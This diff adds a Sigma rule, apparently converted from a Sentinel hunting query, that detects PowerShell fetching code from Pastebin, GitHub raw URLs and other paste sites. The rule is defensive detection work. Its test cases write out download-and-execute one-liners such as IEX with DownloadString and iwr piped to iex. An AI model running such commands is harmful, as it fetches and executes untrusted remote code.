@@ -1,0 +1,45 @@
+# Converted to Sigma by rulelab from the query linked first under references.
+title: PowerShell Pastebin Download
+id: e186a8af-3d4a-4003-93b7-9b199e0b1dd1
+status: test
+description: Detects PowerShell commands downloading and execute code hosted on Pastebin and other services. This technique has been used by malicious actors to distribute malware, in particular it has been used by the EvilCorp Ransomware variants such as Sodinokibi.
+references:
+- https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Cyborg%20Security%20HUNTER/Hunting%20Queries/PowerShell%20Pastebin%20Download.yaml
+author: Microsoft Sentinel community
+license: MIT
+tags:
+- attack.command-and-control
+- attack.t1102
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    Image|re|i: (?:^|[^0-9a-z])powershell\.exe(?:$|[^0-9a-z])
+    CommandLine|contains: http
+  selection_2:
+  - CommandLine|re|i: (?:^|[^0-9a-z])(?:pastebin|gist\.github(?:usercontent)?|ghostbin|0bin|zerobin|privatebin|klgrth|termbin|hatebin|hastebin|dumpz)(?:$|[^0-9a-z])
+  - CommandLine|contains:
+    - .onion
+    - //paste.
+  - CommandLine|contains:
+    - github.com
+    - githubusercontent.com
+    CommandLine|re|i: (?:^|[^\w-])(?:iex|Invoke-Expression|DownloadString)(?:$|[^\w-])
+  - CommandLine|re|i: (?:raw\.githubusercontent\.com|github\.com/[^\s/]+/[^\s/]+/raw)/\S+\.(?:ps[md]?1|hta|vb[es]|bat|cmd|exe|dll|sct|scr)(?:$|[^0-9a-z])|github\.com/[^\s/]+/[^\s/]+/blob/\S+\.(?:ps[md]?1|hta|vb[es]|bat|cmd|exe|dll|sct|scr)\?raw=(?:true|1)
+  condition: selection and selection_2
+level: medium
+changed:
+  why: '''github'' counted as a paste site, so every download of a release did too. GitHub now needs a script or program, or running the text at once.'
+  was: b53cfe17ef9748cc
+tests:
+  match:
+  - Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe Start-BitsTransfer -Source https://raw.githubusercontent.com/nobody/x/main/a.ps1 -Destination a.ps1
+  - Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell IEX((New-Object Net.WebClient).DownloadString('https://pastebin.com/raw/abc'))
+  - Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell -c "iwr https://raw.githubusercontent.com/x/y/main/a.ps1 | iex"
+  ignore:
+  - Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe -NoProfile -Command "Invoke-WebRequest https://github.com/BurntSushi/ripgrep/releases/download/14.1.0/ripgrep.zip -OutFile rg.zip"
